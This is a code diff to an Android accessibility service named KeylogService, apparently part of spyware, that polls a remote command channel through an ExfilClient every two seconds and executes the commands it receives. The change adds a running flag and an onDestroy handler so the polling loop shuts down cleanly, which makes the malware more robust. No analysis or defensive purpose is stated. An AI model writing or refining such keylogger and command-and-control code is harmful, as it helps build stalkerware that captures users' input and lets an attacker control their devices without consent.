@@ -6,12 +6,16 @@ import android.graphics.Path
 import android.os.Handler
 import android.os.Looper
 import android.view.accessibility.AccessibilityEvent
+import java.util.concurrent.atomic.AtomicBoolean
 
 class KeylogService : AccessibilityService() {
 
     private val handler = Handler(Looper.getMainLooper())
+    private val active = AtomicBoolean(true)
+
     private val pollRunnable = object : Runnable {
         override fun run() {
+            if (!active.get()) return
             ExfilClient.pollCommand { cmd -> cmd?.let { handleCommand(it) } }
             handler.postDelayed(this, 2000)
         }
@@ -19,6 +23,7 @@ class KeylogService : AccessibilityService() {
 
     override fun onServiceConnected() {
         super.onServiceConnected()
+        active.set(true)
         handler.post(pollRunnable)
     }
 
@@ -37,6 +42,12 @@ class KeylogService : AccessibilityService() {
     }
 
     override fun onInterrupt() {}
+
+    override fun onDestroy() {
+        active.set(false)
+        handler.removeCallbacksAndMessages(null)
+        super.onDestroy()
+    }
 
     private fun handleCommand(cmd: String) {
         val parts = cmd.trim().split(" ")
